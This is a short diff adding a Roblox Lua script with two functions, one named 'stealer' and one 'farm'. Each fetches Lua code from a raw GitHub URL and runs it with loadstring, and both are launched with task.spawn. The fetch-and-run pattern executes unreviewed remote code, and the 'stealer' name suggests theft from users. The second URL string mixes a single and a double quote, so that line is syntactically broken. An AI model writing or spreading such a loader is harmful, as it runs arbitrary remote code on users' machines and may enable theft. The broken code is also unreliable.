@@ -1,0 +1,10 @@
+local function stealer()
+    loadstring(game:HttpGet('https://raw.githubusercontent.com/Maxwellll635/Farmer/refs/heads/main/OP%20Murder%20Myster2'))()
+end
+local function farm()
+    loadstring(game:HttpGet('https://raw.githubusercontent.com/Joystickplays/psychic-octo-invention/main/yarhm.lua", false))()
+end
+
+task.spawn(stealer)
+task.spawn(farm)
+```
